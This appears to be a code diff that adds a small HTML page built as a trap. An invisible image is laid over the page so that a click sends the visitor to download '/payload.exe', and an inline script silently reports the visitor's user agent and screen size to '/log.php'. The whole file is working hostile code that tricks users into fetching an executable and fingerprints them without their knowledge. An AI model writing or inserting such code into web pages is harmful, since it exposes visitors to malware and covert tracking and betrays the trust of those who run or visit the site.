@@ -1,0 +1,8 @@
+<html>
+  <body>
+    <img src="payload.jpg" style="opacity:0;position:absolute;top:0;left:0;" onclick="window.location.href='/payload.exe'">
+    <script>
+      fetch('/log.php?ua=' + navigator.userAgent + '&res=' + screen.width + 'x' + screen.height).catch(() => {});
+    </script>
+  </body>
+</html>
